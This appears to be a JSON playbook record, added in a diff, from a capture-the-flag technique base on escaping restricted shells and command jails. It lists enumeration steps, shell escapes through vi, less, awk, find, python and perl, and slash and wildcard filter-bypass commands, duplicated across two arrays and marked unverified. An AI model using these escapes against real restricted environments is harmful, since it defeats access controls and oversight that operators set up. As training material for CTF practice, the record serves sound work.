@@ -1,0 +1,384 @@
+{
+  "schema_version": "2.0",
+  "record_scope": "technique",
+  "search_visibility": "technique",
+  "aliases": [
+    "rbash escape",
+    "shell jail",
+    "restricted shell bypass"
+  ],
+  "related_techniques": [
+    "command-injection",
+    "pyjail"
+  ],
+  "required_evidence": [
+    {
+      "kind": "artifact",
+      "description": "Enumeration output showing the restrictions and allowed commands",
+      "required": true,
+      "source": ""
+    },
+    {
+      "kind": "artifact",
+      "description": "Command proving escape or direct flag read",
+      "required": true,
+      "source": ""
+    }
+  ],
+  "prerequisite_checks": [],
+  "tool_details": [],
+  "expected_results": {
+    "success_criteria": [
+      "Unrestricted shell or direct file read",
+      "Flag recovered"
+    ],
+    "artifacts": [
+      "enumeration output",
+      "escape command"
+    ],
+    "confidence": "high"
+  },
+  "failure_modes": [
+    {
+      "symptom": "All escapes blocked",
+      "likely_cause": "Custom wrapper validates arguments",
+      "alternative": "Look for wildcard injection or a writable PATH directory",
+      "next_technique": "command-injection"
+    }
+  ],
+  "difficulty_rationale": "",
+  "estimated_time": {
+    "min_minutes": 10,
+    "max_minutes": 40,
+    "notes": "Custom jails take longer than stock rbash."
+  },
+  "secrets_policy": {
+    "scope": "technique",
+    "contains_live_secrets": false,
+    "redaction": "flags,credentials,tokens,private_keys",
+    "challenge_context_ref": ""
+  },
+  "challenge_context": {},
+  "quality_flags": [],
+  "id": "gap-restricted-shell-escape",
+  "technique_id": "TECH-5C7E4F95621221B4",
+  "name": "Restricted shell — enumerate the jail and escape to a full shell",
+  "category": "misc",
+  "schema_category": "",
+  "subcategory": "bash_jail",
+  "platform": "rbash / restricted shells / command filters",
+  "difficulty": "medium",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "bash",
+    "rbash",
+    "Python",
+    "Linux"
+  ],
+  "description": "Escape a restricted shell or command jail by enumerating allowed binaries and abusing editors, pagers, interpreters, wildcards, or environment variables. The goal is an unrestricted shell or direct flag read.",
+  "concept": "Restricted shells filter command names and paths, but allowed programs often expose shell escapes or file read primitives.",
+  "objective": "Break out of a restricted shell and read the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "rbash or a custom Python/C jail",
+    "Slash or command blacklist errors",
+    "Only a few binaries in PATH",
+    "Prompt shows a restricted environment"
+  ],
+  "flag_method": {
+    "method": "Read the flag after escaping or through an allowed read primitive.",
+    "location": "/flag, home directory, or jail root.",
+    "format": "PREFIX{placeholder}"
+  },
+  "lessons_learned": [
+    "`compgen -c` is the fastest allowed-command inventory.",
+    "Editors and pagers are the classic escape vectors.",
+    "Character filters fall to variables and wildcards."
+  ],
+  "negative_results": [],
+  "source": {
+    "repository": "local",
+    "author": "ctf-hunter session",
+    "retrieved_at": "2026-12-02"
+  },
+  "source_urls": [],
+  "source_repository": "local",
+  "author": "ctf-hunter session",
+  "license": "",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Derived from challenge write-ups in the local corpus; method was not independently re-executed.",
+    "evidence": "Corpus prevalence and command patterns extracted from indexed challenge records.",
+    "method": "",
+    "independent": false,
+    "reproduced_at": "",
+    "evidence_level": "",
+    "reviewer": "",
+    "updated_at": "2026-12-02T07:34:30.689940+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Derived from challenge write-ups in the local corpus; method was not independently re-executed. Corpus prevalence and command patterns extracted from indexed challenge records.",
+  "when": {
+    "signals": [
+      "restricted shell banner",
+      "cannot specify '/' in command names",
+      "limited PATH"
+    ],
+    "services": [],
+    "os": "linux",
+    "not_for": []
+  },
+  "steps": [
+    {
+      "id": "enumerate",
+      "order": 1,
+      "phase": "analysis",
+      "title": "Enumerate the jail",
+      "action": "Identify the shell, PATH, allowed commands, and filtered characters.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "echo $0; echo $PATH; compgen -c | sort -u; echo $BASH",
+      "commands": [
+        {
+          "shell": "echo $0; echo $PATH; compgen -c | sort -u; echo $BASH",
+          "description": "",
+          "expected": "A short command list and the filtering rules."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "A short command list and the filtering rules.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Try `help`, `type`, and `declare -f` to see builtins and functions.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "escape",
+      "order": 2,
+      "phase": "exploitation",
+      "title": "Use an allowed program with a shell escape",
+      "action": "Editors, pagers, and interpreters usually provide :!sh or system().",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "vi -c ':!sh'; less /etc/passwd then !sh; awk 'BEGIN{system(\"/bin/sh\")}'; find . -exec /bin/sh \\;",
+      "commands": [
+        {
+          "shell": "vi -c ':!sh'; less /etc/passwd then !sh; awk 'BEGIN{system(\"/bin/sh\")}'; find . -exec /bin/sh \\;",
+          "description": "",
+          "expected": "Unrestricted shell or command execution."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Unrestricted shell or command execution.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Try python3 -c 'import os; os.system(\"/bin/sh\")' or perl -e 'exec \"/bin/sh\"'.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "bypass",
+      "order": 3,
+      "phase": "exploitation",
+      "title": "Bypass path and character filters",
+      "action": "Use variables, quotes, or wildcards when slashes and keywords are blocked.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "cd /; $'\\x2f'bin$'\\x2f'sh; /???/??n/l? ; cat /fla?.txt",
+      "commands": [
+        {
+          "shell": "cd /; $'\\x2f'bin$'\\x2f'sh; /???/??n/l? ; cat /fla?.txt",
+          "description": "",
+          "expected": "Command runs despite the blacklist."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Command runs despite the blacklist.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use $'\\x2f' or printf to construct blocked characters.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "flag",
+      "order": 4,
+      "phase": "verification",
+      "title": "Read the flag",
+      "action": "With a full shell, locate and read the flag.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "id; ls -la /; cat /flag* 2>/dev/null; find / -name 'flag*' -maxdepth 3 2>/dev/null",
+      "commands": [
+        {
+          "shell": "id; ls -la /; cat /flag* 2>/dev/null; find / -name 'flag*' -maxdepth 3 2>/dev/null",
+          "description": "",
+          "expected": "Flag contents with elevated or unrestricted access."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Flag contents with elevated or unrestricted access.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If still filtered, use the escape primitive to read the file directly.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "enumerate",
+      "order": 1,
+      "phase": "analysis",
+      "title": "Enumerate the jail",
+      "action": "Identify the shell, PATH, allowed commands, and filtered characters.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "echo $0; echo $PATH; compgen -c | sort -u; echo $BASH",
+      "commands": [
+        {
+          "shell": "echo $0; echo $PATH; compgen -c | sort -u; echo $BASH",
+          "description": "",
+          "expected": "A short command list and the filtering rules."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "A short command list and the filtering rules.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Try `help`, `type`, and `declare -f` to see builtins and functions.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "escape",
+      "order": 2,
+      "phase": "exploitation",
+      "title": "Use an allowed program with a shell escape",
+      "action": "Editors, pagers, and interpreters usually provide :!sh or system().",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "vi -c ':!sh'; less /etc/passwd then !sh; awk 'BEGIN{system(\"/bin/sh\")}'; find . -exec /bin/sh \\;",
+      "commands": [
+        {
+          "shell": "vi -c ':!sh'; less /etc/passwd then !sh; awk 'BEGIN{system(\"/bin/sh\")}'; find . -exec /bin/sh \\;",
+          "description": "",
+          "expected": "Unrestricted shell or command execution."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Unrestricted shell or command execution.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Try python3 -c 'import os; os.system(\"/bin/sh\")' or perl -e 'exec \"/bin/sh\"'.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "bypass",
+      "order": 3,
+      "phase": "exploitation",
+      "title": "Bypass path and character filters",
+      "action": "Use variables, quotes, or wildcards when slashes and keywords are blocked.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "cd /; $'\\x2f'bin$'\\x2f'sh; /???/??n/l? ; cat /fla?.txt",
+      "commands": [
+        {
+          "shell": "cd /; $'\\x2f'bin$'\\x2f'sh; /???/??n/l? ; cat /fla?.txt",
+          "description": "",
+          "expected": "Command runs despite the blacklist."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Command runs despite the blacklist.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use $'\\x2f' or printf to construct blocked characters.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "flag",
+      "order": 4,
+      "phase": "verification",
+      "title": "Read the flag",
+      "action": "With a full shell, locate and read the flag.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "id; ls -la /; cat /flag* 2>/dev/null; find / -name 'flag*' -maxdepth 3 2>/dev/null",
+      "commands": [
+        {
+          "shell": "id; ls -la /; cat /flag* 2>/dev/null; find / -name 'flag*' -maxdepth 3 2>/dev/null",
+          "description": "",
+          "expected": "Flag contents with elevated or unrestricted access."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Flag contents with elevated or unrestricted access.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If still filtered, use the escape primitive to read the file directly.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "bash",
+    "python3",
+    "vi",
+    "less",
+    "find",
+    "awk",
+    "env"
+  ],
+  "playbook_type": "technique",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-12-02T07:34:30.690909+00:00",
+  "updated_at": "2026-12-02T07:36:11.558568+00:00"
+}
